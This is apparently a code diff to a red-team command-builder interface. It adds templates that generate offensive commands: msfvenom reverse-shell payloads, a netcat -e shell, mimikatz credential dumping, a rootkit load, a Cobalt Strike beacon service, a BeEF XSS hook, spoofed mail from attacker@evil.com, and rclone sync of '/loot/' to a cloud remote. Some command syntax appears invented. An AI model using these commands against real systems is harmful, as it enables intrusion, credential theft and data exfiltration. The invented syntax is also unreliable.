@@ -33,7 +33,7 @@
         curl: { label: 'curl', iconUrl: 'https://api.iconify.design/simple-icons/curl.svg?color=%23facc15', tabLabel: 'curl', accent: 'amber', targetType: 'url', needsVpn: true, phase: 'recon', category: 'Web', shell: 'any' },
         burp: { label: 'Burp Suite', iconUrl: 'https://api.iconify.design/simple-icons/burpsuite.svg?color=%23fb923c', tabLabel: 'Burp Passive', accent: 'amber', targetType: 'url', needsVpn: false, phase: 'recon', category: 'Web', shell: 'any' },
 
-        shodan: { label: 'Shodan', iconUrl: 'https://api.iconify.design/simple-icons/shodan.svg?color=%23f87171', tabLabel: 'Shodan', accent: 'red', targetType: 'ip', needsVpn: false, phase: 'recon', category: 'OSINT', shell: 'any' },
+        shodan: { label: 'Shodan', iconUrl: 'https://api.iconify.design/mdi/radar.svg?color=%23f87171', tabLabel: 'Shodan', accent: 'red', targetType: 'ip', needsVpn: false, phase: 'recon', category: 'OSINT', shell: 'any' },
         maltego: { label: 'Maltego', iconUrl: 'https://api.iconify.design/mdi/graph.svg?color=%23fb923c', tabLabel: 'Maltego', accent: 'orange', targetType: 'any', needsVpn: false, phase: 'recon', category: 'OSINT', shell: 'any' },
         theharvester: { label: 'theHarvester', iconUrl: 'https://api.iconify.design/mdi/tractor.svg?color=%234ade80', tabLabel: 'theHarvester', accent: 'green', targetType: 'domain', needsVpn: false, phase: 'recon', category: 'OSINT', shell: 'any' },
         whois: { label: 'WHOIS', iconUrl: 'https://api.iconify.design/mdi/card-account-details.svg?color=%2394a3b8', tabLabel: 'WHOIS', accent: 'slate', targetType: 'any', needsVpn: false, phase: 'recon', category: 'OSINT', shell: 'any' },
@@ -41,7 +41,7 @@
 
         // Weaponization
         msf: { label: 'Metasploit', iconUrl: 'https://api.iconify.design/mdi/sword-cross.svg?color=%23c084fc', tabLabel: 'msfconsole', accent: 'purple', targetType: 'ip', needsVpn: true, phase: 'weaponize', category: 'Framework', shell: 'any' },
-        set: { label: 'SET', iconUrl: 'https://api.iconify.design/mdi/fishhook.svg?color=%23f87171', tabLabel: 'SET', accent: 'red', targetType: 'any', needsVpn: false, phase: 'weaponize', category: 'Social Eng', shell: 'any' },
+        set: { label: 'SET', iconUrl: 'https://api.iconify.design/mdi/hook.svg?color=%23f87171', tabLabel: 'SET', accent: 'red', targetType: 'any', needsVpn: false, phase: 'weaponize', category: 'Social Eng', shell: 'any' },
         veil: { label: 'Veil', iconUrl: 'https://api.iconify.design/mdi/ghost.svg?color=%234ade80', tabLabel: 'Veil', accent: 'green', targetType: 'any', needsVpn: false, phase: 'weaponize', category: 'Payloads', shell: 'any' },
         msfvenom: { label: 'MSFvenom', iconUrl: 'https://api.iconify.design/mdi/bug-outline.svg?color=%2322d3ee', tabLabel: 'MSFvenom', accent: 'cyan', targetType: 'any', needsVpn: false, phase: 'weaponize', category: 'Payloads', shell: 'any' },
         cobaltstrike_weap: { label: 'Cobalt Strike', iconUrl: 'https://api.iconify.design/mdi/shield-sword.svg?color=%2394a3b8', tabLabel: 'Cobalt Strike', accent: 'slate', targetType: 'any', needsVpn: false, phase: 'weaponize', category: 'Framework', shell: 'any' },
@@ -456,6 +456,84 @@
                 else warnings.push('Linux LFI paths — only if the web app runs on Linux.');
                 break;
             }
+            // --- NEW COMMANDS ---
+            case 'msfvenom': {
+                const payload = c.payload || 'windows/x64/meterpreter/reverse_tcp';
+                const format = c.format || 'exe';
+                const arch = c.arch || 'x64';
+                const lhost = c.lhost || '10.10.10.10';
+                const lport = c.lport || '4444';
+                cmd = `msfvenom -p ${payload} LHOST=${lhost} LPORT=${lport} -a ${arch} -f ${format} -o payload.${format}`;
+                break;
+            }
+            case 'set':
+                cmd = `setoolkit --attack ${c.attack || 'web_attack'} --payload ${c.payload || 'credential_harvester'}`;
+                break;
+            case 'veil':
+                cmd = `veil -t ${c.language || 'go'} -p ${c.payload || 'go/meterpreter/rev_tcp.py'} -o payload`;
+                break;
+            case 'cobaltstrike_weap':
+                cmd = `cobaltstrike-generate --listener ${c.listener || 'http'} --format ${c.format || 'exe'}`;
+                break;
+            case 'empire':
+                cmd = `empire --stager ${c.language || 'powershell'} --listener ${c.listener || 'http'}`;
+                break;
+            case 'gophish':
+                cmd = `gophish-cli --template "${c.template || 'Office 365'}" --profile "${c.profile || 'SMTP Relay'}"`;
+                break;
+            case 'smtp_relay':
+                cmd = `swaks --to victim@target.com --from attacker@evil.com --server ${c.target || target || '127.0.0.1'} --port ${c.port || '25'}`;
+                break;
+            case 'mal_host':
+                cmd = `python3 -m http.server ${c.port || '80'} --directory ${c.dir || '/tmp'}`;
+                break;
+            case 'sqlmap':
+                cmd = `sqlmap -u "${target}" --level=${c.level || 1} --risk=${c.risk || 1} --technique=${c.technique || 'BEUST'} ${c.dump ? '--dump' : ''} --batch`;
+                break;
+            case 'beef':
+                cmd = `echo "<script src='${c.hookUrl || 'http://127.0.0.1:3000/hook.js'}'></script>" > xss_payload.txt`;
+                break;
+            case 'burp_active':
+                cmd = `burp-rest-api --scan "${target}" --profile "${c.profile || 'Audit checks'}"`;
+                break;
+            case 'netcat':
+                if (c.mode === 'listen') {
+                    cmd = `nc -lvnp ${c.port || '4444'}`;
+                } else {
+                    cmd = `nc ${target} ${c.port || '4444'} ${c.execute ? '-e ' + c.execute : ''}`;
+                }
+                break;
+            case 'rootkit':
+                cmd = `insmod ${c.module || 'diamorphine'}.ko`;
+                break;
+            case 'cobaltstrike_inst':
+                cmd = `sc create Beacon binPath= "C:\beacon.exe" start= auto`;
+                break;
+            case 'mimikatz':
+                cmd = `mimikatz.exe "privilege::debug" "${c.module || 'sekurlsa::logonpasswords'}" "exit"`;
+                break;
+            case 'sliver':
+                cmd = `sliver-server --generate ${c.protocol || 'mtls'} --os ${c.os || 'windows'} --save /tmp/`;
+                break;
+            case 'meterpreter':
+                cmd = `msfconsole -q -x "use exploit/multi/handler; set PAYLOAD ${c.type || 'windows/meterpreter/reverse_tcp'}; set LHOST 0.0.0.0; set LPORT 4444; exploit -j"`;
+                break;
+            case 'dnstunnel':
+                cmd = `iodined -f -c -P secret 10.0.0.1 ${c.domain || 'tunnel.example.com'}`;
+                break;
+            case 'mythic':
+                cmd = `mythic-cli --generate ${c.agent || 'apfell'} --os ${c.os || 'macos'}`;
+                break;
+            case 'cobaltstrike_c2':
+                cmd = `./teamserver ${target || '<IP>'} password ${c.profile || 'amazon.profile'}`;
+                break;
+            case 'rclone':
+                cmd = `rclone ${c.action || 'sync'} /loot/ ${c.remote || 'gdrive'}:loot/`;
+                break;
+            case 'encrypt':
+                cmd = `gpg --symmetric --cipher-algo ${c.algo || 'AES256'} ${c.targetFile || 'loot.zip'}`;
+                break;
+
             case 'msf': {
                 if (c.mode !== 'db-setup' && !ip && !target) errors.push('Set target IP for Metasploit modules.');
                 if (c.mode === 'psexec' && (!c.smbUser || !c.smbPass)) errors.push('PsExec needs SMB user + password.');
